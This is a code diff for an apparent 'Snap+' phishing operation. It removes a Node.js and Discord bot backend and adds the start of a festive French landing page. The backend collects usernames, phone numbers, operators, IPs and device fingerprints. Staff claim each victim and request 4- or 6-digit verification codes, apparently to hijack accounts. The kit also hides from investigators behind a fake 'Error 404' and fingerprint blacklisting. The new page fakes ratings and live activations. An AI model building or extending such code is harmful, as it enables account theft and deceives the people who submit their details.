@@ -1,1132 +1,1116 @@
-require('dotenv').config();
-const fs = require('fs');
-const path = require('path');
-const crypto = require('crypto');
-const {
-    Client,
-    GatewayIntentBits,
-    ActionRowBuilder,
-    ButtonBuilder,
-    ButtonStyle,
-    StringSelectMenuBuilder,
-    StringSelectMenuOptionBuilder,
-    REST,
-    Routes,
-    SlashCommandBuilder,
-    ContainerBuilder,
-    TextDisplayBuilder,
-    SeparatorBuilder,
-    MessageFlags,
-    AttachmentBuilder,
-    MediaGalleryBuilder,
-    MediaGalleryItemBuilder
-} = require('discord.js');
-const express = require('express');
-const cors = require('cors');
-
-const app = express();
-app.use(cors());
-app.use(express.json());
-app.use((err, req, res, next) => {
-    if (err?.type === 'encoding.unsupported' || err?.status === 415) {
-        return res.status(415).json({ success: false, message: 'Unsupported content encoding.' });
-    }
-    next(err);
-});
-
-const BOT_TOKEN = process.env.BOT_TOKEN;
-const CHANNEL_ID = process.env.CHANNEL_ID;
-const CHANNEL_ID_FR = process.env.CHANNEL_ID_FR;
-const CHANNEL_ID_BE = process.env.CHANNEL_ID_BE;
-const CHANNEL_ID_CH = process.env.CHANNEL_ID_CH;
-const CHANNEL_ID_ORANGE = process.env.CHANNEL_ID_ORANGE;
-const CHANNEL_ID_BYPASS = process.env.CHANNEL_ID_BYPASS;
-const CHANNEL_ID_HIT = process.env.CHANNEL_ID_HIT;
-const BYPASS_ROLE_ID = process.env.BYPASS_ROLE_ID;
-const CLAIM_ROLE_ID = process.env.CLAIM_ROLE_ID;
-const ACCESS_ROLE_ID = process.env.ACCESS_ROLE_ID;
-const PORT = process.env.PORT || 25275;
-const MAX_DAILY_REQUESTS = 2;
-
-const DB_FILE = path.join(__dirname, 'database.json');
-
-let postulations = new Map();
-let blacklistedIdentifiers = new Set();
-let blacklistedIPs = new Set();
-let activeBypasses = new Set();
-let dailyQuotaMap = new Map();
-let autoBlacklistedDeviceIds = new Set();
-let autoBlacklistedSignalHashes = new Set();
-const pendingHitUploads = new Map();
-
-const recentBurstMap = new Map();
-const BURST_WINDOW_MS = 15000;
-const BURST_MAX_HITS = 3;
-
-function getDateKey(ts = Date.now()) {
-    const d = new Date(ts);
-    const y = d.getFullYear();
-    const m = String(d.getMonth() + 1).padStart(2, '0');
-    const day = String(d.getDate()).padStart(2, '0');
-    return `${y}-${m}-${day}`;
-}
-
-function hashValue(val) {
-    return crypto.createHash('sha256').update(String(val || '').trim().toLowerCase()).digest('hex');
-}
-
-function loadDatabase() {
-    try {
-        if (fs.existsSync(DB_FILE)) {
-            const rawData = fs.readFileSync(DB_FILE, 'utf8');
-            if (rawData.trim() === '') return;
-            const db = JSON.parse(rawData);
-
-            if (db.postulations) {
-                postulations = new Map(Object.entries(db.postulations));
-            }
-            if (db.blacklistedIdentifiers) {
-                blacklistedIdentifiers = new Set(db.blacklistedIdentifiers);
-            }
-            if (db.blacklistedIPs) {
-                blacklistedIPs = new Set(db.blacklistedIPs);
-            }
-            if (db.activeBypasses) {
-                activeBypasses = new Set(db.activeBypasses);
-            }
-            if (db.dailyQuotaMap) {
-                dailyQuotaMap = new Map(Object.entries(db.dailyQuotaMap));
-            }
-            if (db.autoBlacklistedDeviceIds) {
-                autoBlacklistedDeviceIds = new Set(db.autoBlacklistedDeviceIds);
-            }
-            if (db.autoBlacklistedSignalHashes) {
-                autoBlacklistedSignalHashes = new Set(db.autoBlacklistedSignalHashes);
-            }
-            console.log('✅ [DATABASE] Données chargées avec succès depuis database.json');
-        }
-    } catch (err) {
-        console.error('❌ [DATABASE] Erreur lors du chargement des données :', err);
-    }
-}
-
-function saveDatabase() {
-    try {
-        const db = {
-            postulations: Object.fromEntries(postulations),
-            blacklistedIdentifiers: Array.from(blacklistedIdentifiers),
-            blacklistedIPs: Array.from(blacklistedIPs),
-            activeBypasses: Array.from(activeBypasses),
-            dailyQuotaMap: Object.fromEntries(dailyQuotaMap),
-            autoBlacklistedDeviceIds: Array.from(autoBlacklistedDeviceIds),
-            autoBlacklistedSignalHashes: Array.from(autoBlacklistedSignalHashes)
-        };
-        fs.writeFileSync(DB_FILE, JSON.stringify(db, null, 2), 'utf8');
-    } catch (err) {
-        console.error('❌ [DATABASE] Erreur lors de la sauvegarde :', err);
-    }
-}
-
-loadDatabase();
-
-function blacklistIpAndDeviceForever({ ip, cleanDeviceId, signalsHash }) {
-    if (ip && ip !== 'Non détectée') {
-        blacklistedIPs.add(String(ip).trim());
-    }
-    if (cleanDeviceId) {
-        autoBlacklistedDeviceIds.add(cleanDeviceId);
-    }
-    if (signalsHash) {
-        autoBlacklistedSignalHashes.add(signalsHash);
-    }
-    saveDatabase();
-}
-
-function isIpOrDeviceBlacklisted({ ip, cleanDeviceId, signalsHash }) {
-    if (ip && blacklistedIPs.has(String(ip).trim())) return true;
-    if (cleanDeviceId && autoBlacklistedDeviceIds.has(cleanDeviceId)) return true;
-    if (signalsHash && autoBlacklistedSignalHashes.has(signalsHash)) return true;
-    return false;
-}
-
-function recordAndCheckBurst(keys, now = Date.now()) {
-    for (const k of keys) {
-        if (!k) continue;
-        const arr = (recentBurstMap.get(k) || []).filter(ts => now - ts <= BURST_WINDOW_MS);
-        arr.push(now);
-        recentBurstMap.set(k, arr);
-        if (arr.length > BURST_MAX_HITS) {
-            return true;
-        }
-    }
-    return false;
-}
-
-let globalCooldownEnabled = true;
-let requiredCooldownPosts = 4;
-const cooldownBypassUsers = new Set();
-const cooldownBypassRoles = new Set();
-
-const channelPostCounts = new Map();
-const userLastClaimPostCount = new Map();
-
-const client = new Client({
-    intents: [
-        GatewayIntentBits.Guilds,
-        GatewayIntentBits.GuildMessages,
-        GatewayIntentBits.DirectMessages,
-        GatewayIntentBits.MessageContent
-    ]
-});
-
-client.on('error', (err) => {
-    if (err?.code === 10062 || err?.code === 40060) return;
-    console.error('[CLIENT ERROR]', err?.message || err);
-});
-
-process.on('unhandledRejection', (reason) => {
-    if (reason?.code === 10062 || reason?.code === 40060) return;
-    console.error('[UNHANDLED REJECTION]', reason?.message || reason);
-});
-
-async function safeReply(interaction, payload) {
-    try {
-        if (interaction.replied || interaction.deferred) {
-            return await interaction.followUp(payload);
-        }
-        return await interaction.reply(payload);
-    } catch (e) {
-        if (e?.code !== 10062 && e?.code !== 40060) {
-            console.error('[INTERACTION REPLY ERROR]', e?.message || e);
-        }
-    }
-}
-
-const commands = [
-    new SlashCommandBuilder()
-        .setName('blacklist')
-        .setDescription('Blacklist an IP address permanently (Error 404)')
-        .addStringOption(opt => opt.setName('ip').setDescription('The IP address to blacklist').setRequired(true)),
-    new SlashCommandBuilder()
-        .setName('bypass')
-        .setDescription('Transférer certaines options de numéros vers le salon bypass'),
-    new SlashCommandBuilder()
-        .setName('unbypass')
-        .setDescription('Retirer des options du salon bypass'),
-    new SlashCommandBuilder()
-        .setName('coldown')
-        .setDescription('Gérer le système de cooldown des claims')
-        .addSubcommand(sub =>
-            sub.setName('global')
-                .setDescription('Activer ou désactiver le cooldown globalement')
-                .addBooleanOption(opt => opt.setName('actif').setDescription('Activer (true) ou désactiver (false)').setRequired(true))
-        )
-        .addSubcommand(sub =>
-            sub.setName('limit')
-                .setDescription('Modifier le nombre de numéros à attendre avant de re-claim')
-                .addIntegerOption(opt => opt.setName('nombre').setDescription('Nombre de messages/numéros').setRequired(true).setMinValue(1))
-        )
-        .addSubcommand(sub =>
-            sub.setName('user')
-                .setDescription('Activer ou désactiver le cooldown pour un utilisateur précis')
-                .addUserOption(opt => opt.setName('utilisateur').setDescription("L'utilisateur visé").setRequired(true))
-                .addBooleanOption(opt => opt.setName('actif').setDescription('Cooldown actif (true) ou désactivé/bypass (false)').setRequired(true))
-        )
-        .addSubcommand(sub =>
-            sub.setName('role')
-                .setDescription('Activer ou désactiver le cooldown pour un rôle précis')
-                .addRoleOption(opt => opt.setName('role').setDescription('Le rôle visé').setRequired(true))
-                .addBooleanOption(opt => opt.setName('actif').setDescription('Cooldown actif (true) ou désactivé/bypass (false)').setRequired(true))
-        ),
-    new SlashCommandBuilder()
-        .setName('stats')
-        .setDescription('Afficher les statistiques des numéros reçus')
-        .addStringOption(opt =>
-            opt.setName('periode')
-                .setDescription('La période à analyser')
-                .setRequired(false)
-                .addChoices(
-                    { name: "Aujourd'hui", value: 'today' },
-                    { name: '2 derniers jours', value: '2d' },
-                    { name: '7 derniers jours', value: '1w' },
-                    { name: '30 derniers jours', value: '1m' },
-                    { name: 'Depuis le début', value: 'all' }
-                )
-        )
-];
-
-client.once('clientReady', async () => {
-    console.log(`⚡ [SYSTEM READY] Bot connected as: ${client.user.tag}`);
-    try {
-        const rest = new REST({ version: '10' }).setToken(BOT_TOKEN);
-        await rest.put(Routes.applicationCommands(client.user.id), { body: commands });
-        console.log('✅ Slash commands registered.');
-    } catch (e) {
-        console.error(e);
-    }
-});
-
-function isTimeCooldownActive() {
-    const hours = new Date().getHours();
-    return !(hours >= 23 || hours < 8);
-}
-
-const safe = (value, fallback = 'Not provided') => {
-    const text = String(value ?? fallback)
-        .replace(/@/g, '@\u200B')
-        .replace(/`/g, 'ˋ')
-        .slice(0, 500);
-
-    return text || fallback;
-};
-
-function createContainerForData(data) {
-    let flag = '🌐';
-    let countryCode = 'UN';
-
-    const countries = {
-        France: { flag: '🇫🇷', code: 'FR' },
-        Belgique: { flag: '🇧🇪', code: 'BE' },
-        Suisse: { flag: '🇨🇭', code: 'CH' },
-    };
-
-    if (countries[data.country]) {
-        flag = countries[data.country].flag;
-        countryCode = countries[data.country].code;
-    }
-
-    const timestamp = Math.floor(data.createdAt / 1000);
-    const isClaimed = !!data.claimedBy;
-
-    return new ContainerBuilder()
-        .setAccentColor(data.embedColor)
-        .addTextDisplayComponents(
-            new TextDisplayBuilder().setContent(
-                [
-                    '# ⚡ SNAP+  /  LOG CENTER',
-                    '### NEW VERIFICATION LOG',
-                    `> Reference: \`${safe(data.id)}\``,
-                    '',
-                    'A new verification submission has been received.',
-                    `-# RECEIVED <t:${timestamp}:R> · ${safe(data.statusText, '🟡 AWAITING CLAIM')}`,
-                ].join('\n')
-            )
-        )
-        .addSeparatorComponents(
-            new SeparatorBuilder().setSpacing(2)
-        )
-        .addTextDisplayComponents(
-            new TextDisplayBuilder().setContent(
-                [
-                    '## 🌐 Applicant Details',
-                    '',
-                    '**Country**',
-                    `${flag} ${safe(data.country)}  ·  \`${countryCode}\``,
-                    '',
-                    '**Mobile Operator**',
-                    `\`${safe(data.testOption)}\``,
-                    '',
-                    '**Identifier / Phone**',
-                    `\`${safe(data.identifier)}\``,
-                    '',
-                    '**IP Address**',
-                    `\`${safe(data.ip, '0.0.0.0')}\``,
-                ].join('\n')
-            )
-        )
-        .addSeparatorComponents(
-            new SeparatorBuilder().setSpacing(2)
-        )
-        .addTextDisplayComponents(
-            new TextDisplayBuilder().setContent(
-                [
-                    '## 📌 Management',
-                    '',
-                    '**Assigned Moderator**',
-                    `> ${isClaimed ? `<@${data.claimedBy}>` : 'Not claimed'}`,
-                    '',
-                    '**Claim Status**',
-                    `> ${safe(data.statusText, '🟡 Awaiting claim')}`,
-                    '',
-                    '**Claim Duration**',
-                    `> ${safe(data.claimSpeed, 'Pending assignment')}`,
-                ].join('\n')
-            )
-        )
-        .addSeparatorComponents(
-            new SeparatorBuilder().setSpacing(2)
-        )
-        .addTextDisplayComponents(
-            new TextDisplayBuilder().setContent(
-                [
-                    '-# SNAP+ OPERATIONS  ·  LOG MANAGEMENT',
-                    `-# Generated <t:${timestamp}:F>`,
-                ].join('\n')
-            )
-        );
-}
-
-function getComponentsForData(data) {
-    const isClaimed = !!data.claimedBy;
-
-    const buttonRow = new ActionRowBuilder().addComponents(
-        new ButtonBuilder()
-            .setCustomId(`claim_${data.id}`)
-            .setLabel(isClaimed ? 'Claimed' : 'Claim Log')
-            .setEmoji(isClaimed ? '✅' : '⚡')
-            .setStyle(ButtonStyle.Success)
-            .setDisabled(isClaimed),
-        new ButtonBuilder()
-            .setCustomId(`username_${data.id}`)
-            .setLabel('View Username')
-            .setEmoji('👤')
-            .setStyle(ButtonStyle.Primary)
-    );
-
-    const selectMenu = new StringSelectMenuBuilder()
-        .setCustomId(`select_${data.id}`)
-        .setPlaceholder(isClaimed ? '⚡ Select Staff Action...' : '🔒 Claim required to unlock actions...')
-        .setDisabled(!isClaimed)
-        .addOptions(
-            new StringSelectMenuOptionBuilder().setLabel('Request Code (4 digits)').setValue('send_akayra_4').setEmoji('📩'),
-            new StringSelectMenuOptionBuilder().setLabel('Request Code (6 digits)').setValue('send_akayra_6').setEmoji('📩'),
-            new StringSelectMenuOptionBuilder().setLabel('Blacklist Number').setValue('blacklist_identifier').setEmoji('🚫')
-        );
-
-    const selectRow = new ActionRowBuilder().addComponents(selectMenu);
-
-    return [buttonRow, selectRow];
-}
-
-app.get('/api/check-ip/:ip', (req, res) => {
-    const forwardedIp = String(req.headers['cf-connecting-ip'] || req.headers['x-forwarded-for'] || '').split(',')[0].trim();
-    const paramIp = String(req.params.ip || '').trim();
-    const isBl = (paramIp && blacklistedIPs.has(paramIp)) || (forwardedIp && blacklistedIPs.has(forwardedIp));
-    return res.json({ blacklisted: isBl });
-});
-
-app.post('/api/postulation', async (req, res) => {
-    const {
-        country,
-        username,
-        identifier,
-        testOption,
-        ip,
-        deviceId,
-        deviceSignals,
-        powNonce,
-        powChallenge,
-        dwellTime,
-        hasHumanInput
-    } = req.body;
-
-    if (!country || !username || !identifier || !testOption) {
-        return res.status(400).json({ success: false, message: 'Missing parameters.' });
-    }
-
-    const clientIp = String(
-        req.headers['cf-connecting-ip'] ||
-        String(req.headers['x-forwarded-for'] || '').split(',')[0] ||
-        ip ||
-        ''
-    ).trim();
-
-    const cleanDeviceId = String(deviceId || '').replace(/[^a-zA-Z0-9_-]/g, '').slice(0, 128);
-    const signalsHash = deviceSignals ? hashValue(deviceSignals) : '';
-
-    // 1. IP ou appareil déjà blacklisté à vie -> rejet immédiat sans log Discord
-    if (isIpOrDeviceBlacklisted({ ip: clientIp, cleanDeviceId, signalsHash })) {
-        return res.status(200).json({ success: false, blacklisted: true });
-    }
-
-    // 2. Vérification anti-bot (preuve de travail + comportement humain minimal) -> auto-blacklist IP & appareil
-    const powValid = typeof powChallenge === 'string' &&
-        powChallenge.length >= 8 &&
-        powNonce !== undefined &&
-        crypto.createHash('sha256').update(`${powChallenge}:${powNonce}`).digest('hex').startsWith('000');
-
-    const suspiciousSpeed = typeof dwellTime === 'number' && dwellTime < 1200;
-    const noHumanEvents = hasHumanInput === false;
-
-    if (!powValid || (suspiciousSpeed && noHumanEvents)) {
-        blacklistIpAndDeviceForever({ ip: clientIp, cleanDeviceId, signalsHash });
-        return res.status(200).json({ success: false, blacklisted: true });
-    }
-
-    // 3. Détection de rafale / rotation rapide -> auto-blacklist IP & appareil sans log Discord
-    const burstKeys = [
-        clientIp ? `b_ip_${clientIp}` : '',
-        cleanDeviceId ? `b_dev_${cleanDeviceId}` : '',
-        signalsHash ? `b_sig_${signalsHash}` : ''
-    ].filter(Boolean);
-
-    if (recordAndCheckBurst(burstKeys)) {
-        blacklistIpAndDeviceForever({ ip: clientIp, cleanDeviceId, signalsHash });
-        return res.status(200).json({ success: false, blacklisted: true });
-    }
-
-    // 4. Numéro explicitement blacklisté par le staff (uniquement via action staff)
-    if (blacklistedIdentifiers.has(identifier)) {
-        return res.status(200).json({ success: false, blacklisted: true });
-    }
-
-    const dateKey = getDateKey();
-    const phoneHash = hashValue(`${country}_${identifier}`);
-    const userHash = hashValue(username);
-
-    const keysToCheck = [];
-    if (cleanDeviceId) keysToCheck.push(`dev_${cleanDeviceId}_${dateKey}`);
-    if (signalsHash) keysToCheck.push(`sig_${signalsHash}_${dateKey}`);
-    if (phoneHash) keysToCheck.push(`tel_${phoneHash}_${dateKey}`);
-    if (userHash) keysToCheck.push(`usr_${userHash}_${dateKey}`);
-
-    for (const k of keysToCheck) {
-        if ((dailyQuotaMap.get(k) || 0) >= MAX_DAILY_REQUESTS) {
-            return res.status(429).json({
-                success: false,
-                limitReached: true,
-                message: `Limite atteinte : maximum ${MAX_DAILY_REQUESTS} demandes par jour autorisées.`
-            });
-        }
-    }
-
-    for (const k of keysToCheck) {
-        dailyQuotaMap.set(k, (dailyQuotaMap.get(k) || 0) + 1);
-    }
-    if (keysToCheck.length > 0) {
-        saveDatabase();
-    }
-
-    try {
-        let matchedOption = null;
-        if (testOption === 'Orange') matchedOption = 'Orange';
-        else if (country === 'France') matchedOption = 'France';
-        else if (country === 'Belgique') matchedOption = 'Belgique';
-        else if (country === 'Suisse') matchedOption = 'Suisse';
-
-        let channelId = CHANNEL_ID;
-        let isBypassedLog = false;
-
-        if (matchedOption && activeBypasses.has(matchedOption) && CHANNEL_ID_BYPASS) {
-            channelId = CHANNEL_ID_BYPASS;
-            isBypassedLog = true;
-        } else {
-            if (testOption === 'Orange') {
-                channelId = CHANNEL_ID_ORANGE || CHANNEL_ID;
-            } else if (country === 'France') {
-                channelId = CHANNEL_ID_FR || CHANNEL_ID;
-            } else if (country === 'Belgique') {
-                channelId = CHANNEL_ID_BE || CHANNEL_ID;
-            } else if (country === 'Suisse') {
-                channelId = CHANNEL_ID_CH || CHANNEL_ID;
-            }
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Snap+</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-dark: #060b12;
+            --card-bg: #0c1522;
+            --border-xmas: rgba(239, 68, 68, 0.35);
+            --border-gold: rgba(250, 204, 21, 0.28);
+            --border-input: #1e293b;
+            --accent-gold: #facc15;
+            --accent-red: #ef4444;
+            --accent-green: #22c55e;
+            --text-main: #ffffff;
+            --text-sub: #94a3b8;
+            --text-muted: #cbd5e1;
         }
 
-        const channel = await client.channels.fetch(channelId);
-        if (!channel) return res.status(500).json({ success: false, message: 'Channel not found.' });
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', system-ui, -apple-system, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
 
-        const currentCount = (channelPostCounts.get(channelId) || 0) + 1;
-        channelPostCounts.set(channelId, currentCount);
+        html, body {
+            width: 100%;
+            min-height: 100vh;
+            overflow-x: hidden;
+            background: radial-gradient(circle at top, #132238 0%, #060b12 70%);
+            color: var(--text-main);
+        }
 
-        const postulationId = Math.random().toString(36).substring(2, 11).toUpperCase();
+        body {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+            position: relative;
+        }
 
-        const sessionData = {
-            id: postulationId,
-            country,
-            username,
-            identifier,
-            testOption,
-            ip: clientIp || ip,
-            createdAt: Date.now(),
-            channelId,
-            isBypassed: isBypassedLog,
-            claimedBy: null,
-            akayraRequested: false,
-            digits: 4,
-            isResend: false,
-            blacklisted: false,
-            messageId: null,
-            embedColor: 0xFACC15,
-            statusText: '🟡 Awaiting Claim',
-            claimedByTag: 'Unclaimed',
-            claimSpeed: 'Pending assignment'
-        };
+        .snow-layer {
+            position: fixed;
+            inset: 0;
+            pointer-events: none;
+            z-index: 0;
+            background-image:
+                radial-gradient(2px 2px at 15% 20%, rgba(255, 255, 255, 0.45), transparent),
+                radial-gradient(2.5px 2.5px at 45% 10%, rgba(255, 255, 255, 0.35), transparent),
+                radial-gradient(2px 2px at 75% 35%, rgba(255, 255, 255, 0.4), transparent),
+                radial-gradient(3px 3px at 88% 70%, rgba(255, 255, 255, 0.3), transparent),
+                radial-gradient(2px 2px at 25% 80%, rgba(255, 255, 255, 0.35), transparent);
+            background-size: 320px 320px;
+            animation: snowDrift 18s linear infinite;
+        }
 
-        const container = createContainerForData(sessionData);
-        const actionRows = getComponentsForData(sessionData);
+        @keyframes snowDrift {
+            0% { background-position: 0px 0px, 0px 0px, 0px 0px, 0px 0px, 0px 0px; }
+            100% { background-position: 60px 320px, -40px 320px, 50px 320px, -30px 320px, 40px 320px; }
+        }
 
-        try {
-            const pingMsg = await channel.send({ content: '@everyone' });
-            await pingMsg.delete();
-        } catch (err) {}
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
 
-        const message = await channel.send({
-            components: [container, ...actionRows],
-            flags: MessageFlags.IsComponentsV2
+        @keyframes popFeed {
+            0% { opacity: 0; transform: translateY(4px); }
+            100% { opacity: 1; transform: translateY(0); }
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            background: linear-gradient(180deg, rgba(16, 28, 45, 0.96) 0%, rgba(9, 16, 27, 0.98) 100%);
+            border: 1px solid var(--border-xmas);
+            padding: 32px 22px;
+            border-radius: 24px;
+            max-width: 420px;
+            width: 100%;
+            margin: 0 auto;
+            text-align: center;
+            box-shadow:
+                0 12px 40px rgba(0, 0, 0, 0.75),
+                0 0 24px rgba(239, 68, 68, 0.12),
+                inset 0 1px 0 rgba(255, 255, 255, 0.08);
+            animation: fadeIn 0.4s ease-out;
+        }
+
+        .brand-logo {
+            width: 96px;
+            height: auto;
+            margin-bottom: 10px;
+            filter: drop-shadow(0 0 14px rgba(186, 230, 253, 0.32));
+        }
+
+        h1.brand-title {
+            font-size: 2rem;
+            font-weight: 900;
+            letter-spacing: -0.03em;
+            margin-bottom: 4px;
+            color: #ffffff;
+        }
+
+        h1.brand-title span {
+            color: var(--accent-gold);
+            text-shadow: 0 0 14px rgba(250, 204, 21, 0.35);
+        }
+
+        h2.page-subtitle {
+            font-size: 1.3rem;
+            font-weight: 800;
+            color: #ffffff;
+            margin-bottom: 6px;
+        }
+
+        p.desc-text {
+            font-size: 0.88rem;
+            color: var(--text-sub);
+            margin-bottom: 14px;
+            line-height: 1.45;
+        }
+
+        .social-proof-wrap {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 22px;
+        }
+
+        .rating-pill {
+            display: inline-flex;
+            align-items: center;
+            gap: 7px;
+            padding: 7px 14px;
+            border-radius: 999px;
+            background: rgba(15, 23, 42, 0.9);
+            border: 1px solid rgba(148, 163, 184, 0.18);
+            font-size: 0.8rem;
+            color: #cbd5e1;
+            box-shadow: inset 0 1px 0 rgba(255, 255, 255, 0.05);
+        }
+
+        .rating-stars {
+            color: #facc15;
+            letter-spacing: 1px;
+            font-size: 0.82rem;
+            line-height: 1;
+        }
+
+        .rating-score {
+            font-weight: 800;
+            color: #ffffff;
+        }
+
+        .rating-dot {
+            color: #64748b;
+            font-weight: 700;
+        }
+
+        .rating-count {
+            color: #cbd5e1;
+            font-weight: 500;
+            font-variant-numeric: tabular-nums;
+        }
+
+        .live-activation-text {
+            font-size: 0.78rem;
+            color: #e2e8f0;
+            font-weight: 600;
+            min-height: 20px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            padding: 4px 12px;
+            border-radius: 999px;
+            background: rgba(34, 197, 94, 0.1);
+            border: 1px solid rgba(34, 197, 94, 0.25);
+            animation: popFeed 0.28s ease;
+        }
+
+        .live-dot {
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background-color: #22c55e;
+            box-shadow: 0 0 8px #22c55e;
+            flex-shrink: 0;
+        }
+
+        .live-pseudo {
+            color: var(--accent-gold);
+            font-weight: 800;
+        }
+
+        .form-group {
+            text-align: left;
+            margin-bottom: 18px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 0.72rem;
+            font-weight: 800;
+            color: var(--text-muted);
+            text-transform: uppercase;
+            letter-spacing: 0.08em;
+        }
+
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+            width: 100%;
+        }
+
+        .input-icon {
+            position: absolute;
+            left: 14px;
+            color: var(--accent-gold);
+            font-weight: 700;
+            font-size: 0.92rem;
+            pointer-events: none;
+            white-space: nowrap;
+        }
+
+        input, select {
+            width: 100%;
+            min-width: 0;
+            padding: 14px 16px;
+            border: 1px solid var(--border-input);
+            background-color: rgba(6, 11, 18, 0.9);
+            color: #ffffff;
+            border-radius: 12px;
+            font-size: 0.95rem;
+            outline: none;
+            transition: all 0.2s ease;
+        }
+
+        .has-icon {
+            padding-left: 56px;
+        }
+
+        select {
+            cursor: pointer;
+            appearance: none;
+            -webkit-appearance: none;
+            background-image: url("data:image/svg+xml;charset=UTF-8,%3csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='%23f87171' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3e%3cpolyline points='6 9 12 15 18 9'%3e%3c/polyline%3e%3c/svg%3e");
+            background-repeat: no-repeat;
+            background-position: right 16px center;
+            background-size: 16px;
+            padding-right: 40px;
+        }
+
+        input::placeholder { color: #64748b; }
+        input:focus, select:focus {
+            border-color: var(--accent-gold);
+            box-shadow: 0 0 0 3px rgba(250, 204, 21, 0.12);
+        }
+
+        .btn-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+            margin-top: 8px;
+        }
+
+        .btn-option {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 9px;
+            padding: 12px 10px;
+            border: 1px solid var(--border-input);
+            background-color: rgba(6, 11, 18, 0.9);
+            color: #ffffff;
+            border-radius: 12px;
+            font-size: 0.85rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            user-select: none;
+        }
+
+        .btn-option:hover {
+            border-color: rgba(239, 68, 68, 0.5);
+            background-color: rgba(15, 26, 42, 0.95);
+        }
+
+        .btn-option.selected {
+            border-color: var(--accent-gold);
+            background: linear-gradient(135deg, rgba(220, 38, 38, 0.22), rgba(22, 163, 74, 0.18));
+            color: var(--accent-gold);
+            box-shadow: 0 0 14px rgba(250, 204, 21, 0.18);
+        }
+
+        .op-logo-wrap {
+            width: 24px;
+            height: 24px;
+            border-radius: 6px;
+            background: #ffffff;
+            padding: 2px;
+            flex-shrink: 0;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+
+        .op-logo-wrap img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+            display: block;
+            border-radius: 4px;
+        }
+
+        button.submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #ef4444 0%, #dc2626 45%, #facc15 100%);
+            color: #090d16;
+            border: none;
+            border-radius: 12px;
+            font-size: 0.95rem;
+            font-weight: 900;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            margin-top: 8px;
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            box-shadow: 0 6px 20px rgba(239, 68, 68, 0.25);
+        }
+
+        button.submit-btn:hover {
+            filter: brightness(1.06);
+            transform: translateY(-1px);
+        }
+
+        button.submit-btn:disabled {
+            background: #1e293b;
+            color: #64748b;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        #error-msg {
+            color: #f87171;
+            font-size: 0.85rem;
+            font-weight: 700;
+            margin-top: 14px;
+            min-height: 20px;
+            display: none;
+        }
+
+        .waiting-animation-box {
+            position: relative;
+            width: 190px;
+            height: 190px;
+            margin: 24px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .outer-ring {
+            position: absolute;
+            width: 100%; height: 100%;
+            border-radius: 50%;
+            border: 1.5px solid rgba(239, 68, 68, 0.45);
+            box-shadow: 0 0 25px rgba(239, 68, 68, 0.16), inset 0 0 25px rgba(34, 197, 94, 0.12);
+        }
+
+        .dotted-ring {
+            position: absolute;
+            width: 82%; height: 82%;
+            border-radius: 50%;
+            border: 1.5px dashed rgba(250, 204, 21, 0.55);
+            animation: rotateDotted 12s linear infinite;
+        }
+
+        @keyframes rotateDotted {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+
+        .center-circle {
+            position: absolute;
+            width: 58%; height: 58%;
+            border-radius: 50%;
+            background: radial-gradient(circle at 35% 35%, #fde047 0%, #facc15 55%, #dc2626 100%);
+            box-shadow: 0 0 30px rgba(250, 204, 21, 0.4), inset 0 2px 6px rgba(255, 255, 255, 0.6);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .clock-icon {
+            width: 36px; height: 36px;
+            stroke: #090d16; stroke-width: 2.2; fill: none;
+            stroke-linecap: round; stroke-linejoin: round;
+        }
+
+        p.please-wait {
+            color: var(--accent-gold);
+            font-size: 1.05rem;
+            font-weight: 800;
+            margin-top: 18px;
+        }
+
+        #waiting-section, #code-section, #verifying-section, #blacklisted-section {
+            display: none;
+            animation: fadeIn 0.4s ease;
+        }
+
+        #error-404-page {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100vw; height: 100vh;
+            background-color: #ffffff; color: #000000;
+            font-family: Arial, sans-serif; font-size: 24px; font-weight: bold;
+            padding: 30px; z-index: 99999;
+        }
+    </style>
+</head>
+<body>
+    <div class="snow-layer"></div>
+    <div id="error-404-page">Error 404</div>
+
+    <div class="container" id="main-container">
+        <!-- LOGO SNAPCHAT GIVRÉ AVEC BONNET DE NOËL -->
+        <svg class="brand-logo" viewBox="0 0 220 220" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <defs>
+                <linearGradient id="frostGhost" x1="110" y1="45" x2="110" y2="195" gradientUnits="userSpaceOnUse">
+                    <stop offset="0%" stop-color="#f0f9ff"/>
+                    <stop offset="55%" stop-color="#bae6fd"/>
+                    <stop offset="100%" stop-color="#7dd3fc"/>
+                </linearGradient>
+                <linearGradient id="santaHatGrad" x1="70" y1="22" x2="175" y2="75" gradientUnits="userSpaceOnUse">
+                    <stop offset="0%" stop-color="#ef4444"/>
